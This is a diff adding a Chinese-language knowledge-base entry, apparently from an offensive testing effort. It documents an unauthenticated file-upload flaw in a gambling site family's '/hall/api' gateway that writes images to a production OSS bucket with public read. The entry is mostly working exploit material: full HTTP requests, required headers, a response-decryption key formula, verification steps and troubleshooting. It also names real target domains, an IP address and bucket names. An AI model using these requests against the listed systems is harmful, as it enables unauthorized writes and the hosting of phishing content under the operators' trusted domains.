@@ -1,0 +1,136 @@
+# /hall/api/backstage/customer/uploadFile 零凭据写入生产 OSS 并回吐公有匿名读直链
+
+## 适用面 / 与近邻条目的区别
+- 目标：同族博彩站群 `/hall/api` 真网关（响应带 `X-Env-Go-Biz-*` 头），不是主站前端域。
+- **零账号零会话**：token 头整字段删除、不带 Cookie 即可受理。
+- 本条是 **`backstage/customer/uploadFile`**（customer 子命名空间，服务端固定前缀 `feedback/upload/`），与同 bucket 上其它落点不同：
+  - `backstage/upload` + `Upload-Business-Id: claim` → `claim/upload/`（kb#554）
+  - `finance/certify/uploadpay` → `pay/`（kb#608）
+  - `backstage/upload` guest KYC_HIP 分支 → 私有目录 + STS 预签名读 URL（kb#555）
+  - **本条** → `feedback/upload/`，**公有直链可读**，不同端点、不同 handler、不需 Upload-Business-Id
+  - `backstage/upload/claim/upload/` → `claim/upload/`，对象键 `uid_timestamp` 可预测（kb#554）
+- 已验证实例：
+  | siteCode | 入口 | bucket 模式 | 验证来源 |
+  |---|---|---|---|
+  | 1565 | api_domain | `<bucket>-1565-ppp.oss-accelerate.aliyuncs.com` | task#154 / finding#692 |
+  | 2860 | https://js.pk177.win | `0kxzw8-2860-ppp.oss-accelerate.aliyuncs.com` | task#194 / finding#1711 |
+  | 101 | 裸 IP `146.103.79.17`，Host 字面量 `153.43.236.38` | `ma0qqr-101-ppp.oss-accelerate.aliyuncs.com` | task#245 / finding#3906 |
+  | 2530 | *.a02.azurefd.net | `6a1jho-2530-ppp.oss-accelerate.aliyuncs.com` | task#248 / finding#3508 |
+
+## 前置条件
+1. 一个合法的同族入口（api_domain，或裸 IP + `Host: <真实 vhost 字面量>`；从主站 `/cocos/config_data.json` 解密取得，见 kb#512；直打主站前端域会吃 SPA 404 假阴性）。
+2. 零账号零凭据：`token` 头**整字段删除**（不填空值、不填随机值），无 Cookie。
+3. 一个 ≥74B 的合法 PNG（服务端会真解析并重编码，纯魔数头不够）。
+4. 完整设备头族：`siteCode` / `domain` / `platformType` / `currency` / `language`，以及 `Image-Validation-Mode: loose`。
+5. 响应体为 cipher 时，用 `k1 = md5(guest_token + md5(guest_token))[2:18]`，AES-128-CBC/ZeroPadding，`IV=5421698523412578` 解密。
+
+## 复现步骤
+
+### 0) 档位基线（排除统一伪造 200 / 前缀通配）
+```
+POST /hall/api/backstage/customer/qaRnd<随机> HTTP/1.1
+Host: <api_domain 或 vhost 字面量>
+siteCode: <siteCode>
+domain: <主站域名>
+Content-Type: multipart/form-data; boundary=----ctl
+
+<同上 multipart 体>
+→ 404 / 9B "Not Found"，响应头仅 X-Env-Gateway，无任何 X-Env-Go-Biz-*
+```
+对照阳性叶：`200 / 171~173B` + `X-Env-Go-Biz-Backstage: 0`。两态明确分叉 ⇒ 非通配放行。
+
+### 1) 零凭据 multipart 写入（决定性）
+```http
+POST /hall/api/backstage/customer/uploadFile?siteCode=<siteCode>&currency=CNY&language=zh HTTP/1.1
+Host: <api_domain 或 vhost 字面量>
+siteCode: <siteCode>
+currency: CNY
+language: zh
+platformType: 5
+domain: <主站域名>
+Image-Validation-Mode: loose
+x-device: <uuid>
+x-request-id: <md5>
+Content-Type: multipart/form-data; boundary=----u
+（token 头整字段删除，无 Cookie）
+
+------u
+Content-Disposition: form-data; name="uploadfile"; filename="probe.png"
+Content-Type: image/png
+
+<合法 PNG 字节>
+------u--
+```
+判据：
+```
+HTTP/1.1 200
+X-Env-Go-Biz-Backstage: 0
+{"code":1,"msg":"返回成功","time":...,"data":{"fileLink":"https://<bucket>-<siteCode>-ppp.oss-accelerate.aliyuncs.com/feedback/upload/<数字前缀>_<时间戳>.png"}}
+```
+- 字段名必须**精确为 `uploadfile`**；路径前缀由服务端固定为 `feedback/upload/`，客户端文件名不参与路径。
+- `<数字前缀>`：带会话时等于本账号 uid（如 881898170），token 头删除后变成另一数字（如 16967268），不影响受理。
+- 裸 IP 入口必须带真实 vhost 的 `Host:` 字面量，否则走不到租户路由。
+
+### 2) 匿名回读（证明公有读）
+两种等价信道，任选：
+```
+# 2a) 直连桶域
+GET https://<bucket>-<siteCode>-ppp.oss-accelerate.aliyuncs.com/feedback/upload/<...>.png
+# 2b) 经目标主机静态路由（不碰第三方桶域，更干净）
+GET /feedback/upload/<...>.png
+Host: <主站/静态节点 IP 或域名>
+```
+判据（三条同时成立才算数）：
+- `200` / `Content-Type: image/png` / `x-oss-object-type: Normal`
+- `ETag` == body 的 md5（逐字节相等）
+- `Last-Modified` 与上传同刻
+> 本族对输入图片做**确定性重编码**：输入 74B → 输出 95B；69B → 90B；115B → 137B。所以 `Content-Length` 与输入不等是正常的，别当成「没落盘」。
+
+### 3) A/B 单变量（证明认证缺失，不是会话内合法上传）
+同一 PNG、同一组设备头、同端点 multipart，唯一差异为 token 头是否存在：
+- A：带真实会话 → `200` + `code:1` + fileLink（key 前缀 = 本账号 uid）
+- B：token 头整字段删除 → `200` + `code:1` + 新 fileLink（key 前缀变成另一数字）
+⇒ 两态同码同结构，仅前缀随身份变化，认证门缺失成立。
+
+### 4) 内容可控对照（排除固定桩）
+换一张不同内容的合法 PNG 再传 → 返回**全新 key**，匿名回读的 `Content-Length` 与 `ETag` 均随之变化。
+（同一端点零凭据连发 3 发全部 `code:1`，受理稳定可重复。）
+
+### 5) 格式闸门（严格边界）
+同零凭据态传 `text/html`：
+```
+→ 200 / {"errorCode":4112416,"code":416,"msg":"您上传的文件格式或者文件大小不符合"}
+   （英文 skin 文案："The file format or file size you uploaded does not comply with"）
+   仍带 X-Env-Go-Biz-Backstage: 0
+```
+⇒ 服务端真解析图片，仅放行图片类。
+
+### 6) 私有性对照（同族 `backstage/upload` 的 KYC_HIP 分支）
+写 `siteadmin/private/kyc/hip/` 后，无签名 GET 该 key → `403 AccessDenied`（`You do not have read permission on this object.`）
+⇒ 私有目录读控制正常，预签名 URL 才是其公网通道。**不要**因为见到桶域名就假设整桶可读。
+
+## 影响边界（如实，别放大）
+- `code:1 + fileLink` **不等于**上分/出款成功，本端点无任何资金/审核语义，只是静态素材落点。
+- 生产 bucket 公有读目录，写入即产生匿名可访问公开 URL ⇒ 可托管非预期内容/钓鱼图/存储型内容投放载体，且挂在运营方自有域名与可信 bucket 下。
+- **不是** command execution：对象 `Content-Type: image/png`，经 CDN 无解析执行面。
+- **明确证否加余额链路**（task#194 实测）：用零凭据写出的 fileLink 回填 `POST /backstage/customer/feedback`（该接口本身有 1 次/小时频控，回 `{"errorCode":4112418,"code":418,"msg":"Only one submission per hour"}`）后，`getUserFeedback.availableRewards` 恒 0、`result[0].bonus` 恒 0、`getAwardInfo.bonus` 恒 "0.00"、`finance/claim/userInfo.totalDeposit`=0、`yuebao/index.gameGold`/`yuebaoGold`=0，全程零变动 ⇒ 该写面不回联任何入金单，不要把它当加余额机理。
+- 对象键 `<数字前缀>_<时间戳>.<ext>` 不可预测，不构成可枚举读面；未做路径穿越、未覆盖他人对象、未列举桶。
+
+## 证伪条件
+1. token 头删除态回落到 `402`/`4112402` 或 `41050`，而非 `code:1` + `feedback/upload/` fileLink → 零凭据受理不成立。
+2. 回读该 fileLink 非 200，或 `ETag ≠ md5(body)` → 落盘/公有读判断错。
+3. 换不同内容图片得到同一 key / 同一 ETag → 固定桩。
+4. 合法 HTML 也能 `code:1` 回吐链接 → 应升级为任意文件写。
+
+## 失败时的常见原因（按概率）
+1. **用 JSON body** → 恒 200/402 `4112402`；本端点只消费 multipart。空体同样只拿到 414/402（载体错）。
+2. **字段名写成 `file` / `upload`** → 参数门 41120 或 402；只能是 `uploadfile`。
+3. **内容不是合法图片** → 416 文件格式不符；服务端真解析。
+4. **打主站前端域名** → SPA 404；必须打 api_domain / 真网关。
+5. **裸 IP 不带 Host 字面量** → 路由门，走不到租户。
+6. **缺 `Image-Validation-Mode: loose` 或设备头族** → 退化到参数门。
+7. **把 404/9B 当路径写错** → 那是命名空间未挂载档（见 kb#531）。
+8. **走平台代理** → 该目标族常见 TLS 握手失败 / 改写响应，用 `curl --noproxy '*'` 或 `requests trust_env=False` 直连。
+
+## 纪律
+命中一次即停：不落脚本、不做目录穿越、不做 bucket 列举、不写他人对象。
